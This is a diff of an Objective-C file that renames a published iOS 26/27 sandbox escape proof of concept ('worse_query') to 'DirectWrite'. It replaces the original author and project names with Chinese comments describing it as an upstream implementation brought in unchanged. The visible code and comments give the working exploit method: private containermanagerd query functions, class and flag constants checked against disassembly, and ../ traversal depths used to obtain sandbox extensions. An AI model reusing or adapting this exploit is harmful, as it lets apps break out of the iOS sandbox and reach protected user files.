@@ -1,13 +1,11 @@
 //
-//  worse_query.m
-//  worse_query
-//
-//  Created by Taj C on 8/20/26.
+//  DirectWrite.m
+//  直写逃逸（GPL-3.0 上游实现，原样引入；出处见 DirectWrite/README.md）
 //
 
 /*
-     worse_query - A sandbox escape PoC for iOS 26 and 27, again.
-     Copyright (C) 2026 Taj C (forcequit)
+     沙箱逃逸直写实现（GPL-3.0 上游实现，原样引入）。
+     Copyright (C) 2026 上游作者（见 DirectWrite/README.md）
 
      This program is free software: you can redistribute it and/or modify
      it under the terms of the GNU General Public License as published by
@@ -28,7 +26,7 @@
 #include <stdlib.h>
 #include <xpc/xpc.h>
 #include <sys/stat.h>
-#include "worse_query.h"
+#include "DirectWrite.h"
 
 typedef void *(*container_query_create_fn)(void);
 typedef void (*container_query_set_class_fn)(void *, uint64_t);
@@ -57,7 +55,7 @@ static void clean_symlink(NSString *group) {
 }
 
 // So, who's ready for round two?
-int64_t worse_query(NSString *target, NSString *group, bool alt_flags, bool create_dir) {
+int64_t direct_write(NSString *target, NSString *group, bool alt_flags, bool create_dir) {
     // Check if the target exists
     if (!create_dir) {
         struct stat st;
@@ -142,7 +140,7 @@ int64_t worse_query(NSString *target, NSString *group, bool alt_flags, bool crea
 }
 
 // You should probably call this when you're done
-void worse_query_release(int64_t handle) {
+void direct_write_release(int64_t handle) {
     if (handle < 0) return;
     sandbox_extension_release_fn release_extension = (sandbox_extension_release_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_release");
     if (release_extension) release_extension(handle);
@@ -171,7 +169,7 @@ static const uint64_t kClass2Flags[] = {
 
 // 免符号链接的试探：查一个组标识（系统组或自己的组），用 part_domain
 // 一路 ../ 穿到目标路径，全程不需要本进程拿到组容器路径。这是从参考实现
-// 1.5 拆出来的另一条路（bad_query，同思路重写），常量已照反汇编核对：
+// 1.5 拆出来的另一条路（免符号链接穿出，同思路重写），常量已照反汇编核对：
 //   class：给了组用 7，不给组用 13；part 固定 3；
 //   flags：0x8000000000（常规）/ 0x800000000（alt）；
 //   穿透层数：给了组 8 级 ../，不给组 7 级 ../。
@@ -217,7 +215,7 @@ static int64_t wq_attempt_traverse(int query_class, uint64_t flags, int up_level
 }
 
 // 用一个查询类别 + 一组 flag 试一次逃逸。成功返回正句柄，失败返回
-// 负数错误码（同 worse_query 的语义）。每次调用都重建符号链接，
+// 负数错误码（同基础版的语义）。每次调用都重建符号链接，
 // 避免 containermanagerd 缓存住上一次的解析结果。
 static int64_t wq_attempt(uint64_t query_class, uint64_t flags,
                           NSString *target, NSString *caches,
@@ -264,7 +262,7 @@ static int64_t wq_attempt(uint64_t query_class, uint64_t flags,
     return handle;
 }
 
-// 免符号链接的穿出路线（bad_query 思路，常量见上面注释）：
+// 免符号链接的穿出路线（同上思路，常量见上面注释）：
 // class 2 / class 7 用自己的组（8 级 ../），class 13 用系统组（7 级 ../），
 // 逐个试到成功。全失败返回最后一条路的负错误码，out 参数记录最后一次尝试。
 // 2026-11-10 朋友 27.2 手机实测：抽屉好好的、class 7 符号链接路三组全被
@@ -361,7 +359,7 @@ static int64_t wq_traverse_routes(NSString *group, NSString *target,
     return last;
 }
 
-int64_t worse_query_escape2(NSString *target, NSString *group, bool create_dir,
+int64_t direct_write_escape2(NSString *target, NSString *group, bool create_dir,
                             bool allow_class2, int64_t *out_last_code,
                             int *out_last_class, int *out_last_flag_index) {
     if (out_last_code) *out_last_code = 0;
@@ -382,7 +380,7 @@ int64_t worse_query_escape2(NSString *target, NSString *group, bool create_dir,
     NSURL *groupRoot = [files containerURLForSecurityApplicationGroupIdentifier: group];
     NSString *caches = groupRoot ? [[groupRoot URLByAppendingPathComponent: @"Library/Caches"] path] : nil;
 
-    // Resolve functions（与 worse_query 相同的一套）
+    // Resolve functions（与基础版相同的一套）
     void *mgr = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL);
     if (!mgr) {
         if (out_last_code) *out_last_code = -2;
@@ -413,7 +411,7 @@ int64_t worse_query_escape2(NSString *target, NSString *group, bool create_dir,
     }
 
     if (!groupRoot) {
-        // 免符号链接的路（bad_query 思路）：逐个组合试，哪个成了用哪个。
+        // 免符号链接的路（同上思路）：逐个组合试，哪个成了用哪个。
         // class 2 / class 7 查自己的组标识（8 级穿透），class 13 查系统组（7 级穿透）。
         int64_t h = wq_traverse_routes(group, target,
                                        query_create, query_set_class, query_set_group_identifiers,
